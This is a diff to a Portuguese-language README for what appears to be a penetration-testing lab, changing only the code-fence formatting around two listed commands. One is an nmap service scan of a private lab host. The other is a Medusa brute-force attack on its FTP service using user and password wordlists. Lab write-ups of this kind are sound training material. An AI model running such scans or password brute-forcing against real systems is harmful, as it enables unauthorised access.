@@ -16,9 +16,9 @@ As mesmas vulnerabilidades (senhas fracas) foram detectadas em todas as atividad
 ## Principais comandos utilizados no laboratório:
 
 Enumeração de portas e serviços
-bash
+'''bash
 nmap -sV -p 21,22,80,139,445 192.168.56.102
 
 Força bruta no serviço FTP com Medusa
-bash
+'''bash
 medusa -h 192.168.56.102 -U users.txt -P pass1.txt -M ftp -t 6
